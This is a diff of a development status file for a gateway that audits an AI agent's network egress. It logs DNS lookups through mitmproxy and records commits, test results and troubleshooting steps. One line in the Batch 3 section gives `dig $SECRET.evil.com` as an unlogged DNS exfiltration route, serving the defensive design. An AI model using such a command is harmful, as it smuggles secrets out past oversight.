@@ -6,14 +6,57 @@
 - **Start Date**: 2026-08-11T13:36:55Z
 - **Last Updated**: 2026-11-17
 - **Branch**: `feature/audit-inception`
-- **Current Stage**: CONSTRUCTION — completion plan, **Batch 2 done and
-  live-verified (2026-11-17, host smoke 30/30); Batch 3 (DNS logging) next**
+- **Current Stage**: CONSTRUCTION — completion plan, **Batch 3 (DNS logging)
+  implemented and committed (2026-11-17); awaiting the user's host smoke runs**
 
-## ▶ RESUME POINT (next session) — start Batch 3 (DNS logging)
+## ▶ RESUME POINT (next session) — Batch 3 host smoke results
 
-**State (2026-11-17):** Batch 2 is committed and live-verified (host smoke
-`tests/smoke/audit-batch2.sh` 30/30). The completion plan is approved, so
-Batch 3 needs no new approval gate. Keep this file and `audit.md` current.
+**State (2026-11-17):** Batch 3 is committed (`cd3b8f5` gateway DNS path +
+healthcheck, `0cdad02` summary, `c30c1d3` wording, `4f3635c` smoke script).
+Dev checks green: 73/73 bats, 64 python tests, shellcheck clean apart from
+the old SC2004, `sh -n`/`bash -n`, py_compile. Also run against a **real
+mitmdump 11.1.3** outside Docker (scratchpad venv, no iptables): the
+healthcheck passes with the addon and fails without it or with nothing
+listening; A/AAAA/TXT/NXDOMAIN over UDP and TCP are logged, the TXT as
+forwarded to `127.0.0.11:53`; the chain verifies. The smoke script was run
+against a fake docker (good 39/39; Batch 2 gateway, unhealthy gateway and a
+leaking internal network all reported). **Nothing verified in a real
+container yet.** No image rebuild expected (dns mode is part of mitmproxy;
+entrypoint, addon and `healthcheck.py` are bind-mounted; the smoke preflight
+checks python3 + mitmdump in the image). The user runs
+`tests/smoke/audit-batch3.sh`, then `audit-batch2.sh` as a regression.
+
+**What was built (vs. the brief below):** as planned, plus refinements found
+when checking the 11.1.3 / mitmproxy_rs 0.11.5 source (see `audit.md`): DNS
+listener bound to 127.0.0.1 (`--mode dns@127.0.0.1:5353`); one `dns` record
+per query written at `dns_request` (mitmproxy's resolver runs first, so
+A/AAAA carry rcode + answers, other types `upstream`); filter REJECT
+`trigon-blocked:dns` for agent packets to 127.0.0.11 (backstop if Docker's
+DNAT ever runs first); healthcheck = `compose/audit/healthcheck.py`, a TXT
+query for `trigon-healthcheck.invalid` that only the addon answers (not
+logged, never leaves the gateway); summary counts DNS apart, lists every
+name escaped for the terminal, and no longer calls a DNS-only session
+zero-egress. Documented caveats (design §3.1): addressed resolver not
+recorded; forwarded non-A/AAAA queries go upstream whole (`bytes_out`
+logged); DoH/DoT logged by destination only; a lookup in flight at gateway
+stop is unlogged.
+
+**What to look at if the smoke run fails:**
+- Gateway never healthy → `docker logs …-audit-gw-1`: mitmdump refusing the
+  dns mode or the bind; or `healthcheck.py` output in
+  `docker inspect --format '{{json .State.Health}}'` ("not with the audit
+  addon's marker" = addon not loaded / sentinel not answered).
+- Healthy but agent lookups fail/time out → UDP reply path: check
+  `iptables -t nat -L TRIGON_DNS -v -n` counters and that replies leave
+  from 127.0.0.1 (conntrack un-NAT); `blocked dns>0` = Docker's DNAT ran
+  first (rule order).
+- Names missing from the log → `dns_request` not reached for that path
+  (e.g. TCP), or the agent's resolver used something other than :53.
+- `--air-gap` leak reported → **ask the user** before touching plain
+  `--air-gap` (CVE-2024-29018 class; fixed in Moby 26.0.0/25.0.5/23.0.11).
+
+### Batch 3 brief (as planned, 2026-11-17)
+
 Decided 2026-11-17 (KVM/AgentSight question, see `audit.md`): Batch 3 stays.
 AgentSight only observes, so it can't replace an enforced DNS path
 (`docs/internal/agentsight-feasibility.md` §5).
@@ -281,6 +324,10 @@ location (issue 2) and support concurrent sessions. Batches in order:
 - Update `--help`/README "ALL egress" wording to the precise guarantee.
 
 **Batch 3 — DNS logging (the hard one; biggest remaining hole):**
+- **Progress (2026-11-17):** implemented and committed (`cd3b8f5`, `0cdad02`,
+  `c30c1d3`, `4f3635c`); dev checks green; awaiting the host smoke runs
+  (`tests/smoke/audit-batch3.sh`, then `audit-batch2.sh`). Details in the
+  RESUME POINT at the top.
 - The agent resolves via Docker's embedded resolver 127.0.0.11; Docker's own nat
   OUTPUT DNAT runs before our appended rules and dockerd does the upstream lookup,
   so DNS never touches mitmproxy → `dig $SECRET.evil.com` exfiltrates unlogged.
